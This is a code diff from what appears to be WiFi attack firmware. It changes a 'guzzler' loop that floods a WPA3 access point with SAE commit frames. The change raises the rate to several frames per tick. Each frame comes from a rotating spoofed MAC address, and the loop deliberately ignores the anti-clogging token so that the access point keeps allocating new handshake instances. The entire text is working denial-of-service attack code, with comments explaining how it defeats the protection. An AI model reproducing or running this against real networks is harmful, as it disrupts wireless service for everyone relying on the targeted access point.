@@ -8822,23 +8822,29 @@ void WiFiScan::guzzlerAttackLoop(uint32_t currentTime) {
       this->changeChannel(access_point.channel);
 
     if (currentTime - access_point.guz_last_ms >= CookieGuzzler::BURST_INTERVAL_MS) {
-      bool mac_unset = true;
-      for (int b = 0; b < 6; b++)
-        if (access_point.guz_src[b]) { mac_unset = false; break; }
+      // Aggressive burst: TX_PER_TICK commits per interval, each with fresh
+      // crypto so every frame is a new SAE instance to the AP. delay(1)
+      // between frames yields to the sniffer queue and the idle task.
+      for (uint8_t n = 0; n < CookieGuzzler::TX_PER_TICK; n++) {
+        bool mac_unset = true;
+        for (int b = 0; b < 6; b++)
+          if (access_point.guz_src[b]) { mac_unset = false; break; }
 
-      // Rotate to a fresh spoofed MAC once the burst budget is spent, so the
-      // AP keeps building new SAE instances instead of completing old ones.
-      if (mac_unset || CookieGuzzler::burst_exhausted(access_point.guz_burst,
-                                                      CookieGuzzler::DEFAULT_BURST_LEN)) {
-        generateRandomMac(access_point.guz_src);
-        access_point.guz_burst = 0;
+        // Rotate to a fresh spoofed MAC once the burst budget is spent, so the
+        // AP keeps building new SAE instances instead of completing old ones.
+        if (mac_unset || CookieGuzzler::burst_exhausted(access_point.guz_burst,
+                                                        CookieGuzzler::DEFAULT_BURST_LEN)) {
+          generateRandomMac(access_point.guz_src);
+          access_point.guz_burst = 0;
+        }
+
+        // Muted peer: never echo the anti-clogging token back (include_act = false)
+        if (this->sendSAECommitFrame(access_point.bssid, access_point.guz_src, false))
+          access_point.guz_tx++;
+
+        access_point.guz_burst++;
+        delay(1);
       }
-
-      // Muted peer: never echo the anti-clogging token back (include_act = false)
-      if (this->sendSAECommitFrame(access_point.bssid, access_point.guz_src, false))
-        access_point.guz_tx++;
-
-      access_point.guz_burst++;
       access_point.guz_last_ms = currentTime;
       access_points->set(i, access_point);
     }
